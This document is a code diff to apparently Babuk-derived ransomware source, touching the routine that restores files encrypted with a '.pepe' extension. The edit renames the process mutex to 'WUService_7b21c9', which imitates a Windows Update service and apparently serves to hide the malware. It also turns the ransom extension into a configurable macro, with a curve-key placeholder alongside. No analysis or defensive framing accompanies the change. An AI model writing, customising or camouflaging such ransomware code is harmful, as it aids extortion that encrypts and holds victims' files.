@@ -31,7 +31,10 @@ static const WCHAR* black[] = { L"Windows", L"Windows.old", L"Tor Browser", L"In
 
 static BYTE m_priv[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
-#define VERSION_MUTEX "DoYouWantToHaveSexWithCoungDong"
+#define VERSION_MUTEX "WUService_7b21c9"
+
+#define RANSOM_EXT L".pepe"
+#define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
 
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
@@ -62,7 +65,7 @@ void _decrypt_file(WCHAR* filePath) {
 
     if (WCHAR* newName = (WCHAR*)_halloc(32768 * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
-        (newName + (lstrlenW(filePath) - 6))[0] = L'\0';
+        (newName + (lstrlenW(filePath) - RANSOM_EXT_LEN))[0] = L'\0';
         MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING);
 
         fileOffset.QuadPart = 0;
@@ -190,7 +193,7 @@ void find_files_recursive(LPCWSTR dirPath)
                 else {
                     for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
                         if (fd.cFileName[i] == L'.') {
-                            if (lstrcmpiW(fd.cFileName + i, L".pepe") == 0) {
+                            if (lstrcmpiW(fd.cFileName + i, RANSOM_EXT) == 0) {
                                 _que_push(localDir);
                             }
                             else goto skip;
